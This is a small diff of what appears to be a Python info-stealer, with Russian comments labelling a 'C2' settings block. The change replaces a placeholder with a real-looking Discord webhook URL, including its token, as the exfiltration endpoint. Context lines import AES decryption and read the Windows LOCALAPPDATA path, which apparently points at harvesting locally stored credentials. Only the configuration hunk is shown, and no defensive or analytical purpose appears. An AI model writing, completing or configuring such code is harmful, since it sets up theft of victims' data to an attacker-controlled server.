@@ -15,7 +15,7 @@ from Crypto.Cipher import AES
 from pathlib import Path
 
 # ============ НАСТРОЙКИ C2 ============
-C2_URL = "ССЫЛКА_НА_ТВОЙ_ВЕБХУК"  # <--- ЗАМЕНИ (Discord Webhook или свой сервер)
+C2_URL = "https://discord.com/api/webhooks/1578063462532251728/ppSQA8vFbOEIloavFaQpu4TNRtAb8BWk1jLxYk25wsBIDb62YU_FzpT_8ZWOEna48dxb"  # <--- ЗАМЕНИ (Discord Webhook или свой сервер)
 # =======================================
 
 LOCAL = os.environ.get("LOCALAPPDATA", "")
